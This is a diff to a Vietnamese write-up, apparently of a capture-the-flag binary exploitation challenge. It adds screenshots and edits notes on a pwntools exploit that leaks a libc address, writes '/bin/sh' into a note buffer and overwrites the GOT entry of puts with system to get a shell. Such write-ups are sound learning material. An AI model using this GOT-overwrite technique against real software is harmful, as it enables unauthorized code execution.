@@ -50,11 +50,12 @@ libc.address = libc_leak - 0x60100
 
 - Em truy cập ngược lên và in ra được địa chỉ libc của hàm printf, rồi từ đó tính được offset libc base
 
-### Ghi biến note
+### Ghi /bin/sh vào biến note
 ```py
 p.sendlineafter(b'lua chon> ',b'3')
 p.sendlineafter(b'loi nhan: ',b'/bin/sh\0')
 ```
+<img width="790" height="100" alt="Screenshot 2026-12-21 205314" src="https://github.com/user-attachments/assets/e5f50b1a-d539-4e1d-bc8a-768a2012c72b" />
 
 ### Ghi đè GOT hàm puts và thực thi system
 ```py
@@ -65,6 +66,8 @@ p.sendlineafter(b'gia tri: ', hex(libc.sym['system']).encode())
 
 p.sendlineafter(b'lua chon> ',b'4')
 ```
+<img width="938" height="268" alt="Screenshot 2026-12-21 205305" src="https://github.com/user-attachments/assets/21e36850-329b-4d7e-85da-a43111245980" />
+
 - Do đến lúc đầu khi ghi đè GOT hàm puts em gửi `p64(libc.sym[system])` nhưng lại gặp lỗi. Lúc đó em đổi sang cách in ra địa chỉ system, rồi copy và nhập từ bàn phím vào, sau đó chọn option 4 và tạo shell.
 - Lúc sau em mới nhớ ra `%lx` nhận vào ký tự hex, còn nếu dùng p64 thì nó sẽ tạo ra byte thô.
 - Ví dụ: p64(0xdeadbeef) thì nó sẽ tạo ra các byte `\xef\xbe\xad\xde\x00\x00\x00\x00`, mặc dù nhìn vào nó là byte dạng hex nhưng khi truyền vào stdin là số nguyên. Do đó mà scanf với `%lx` không nhận mà trả về giá trị 0.
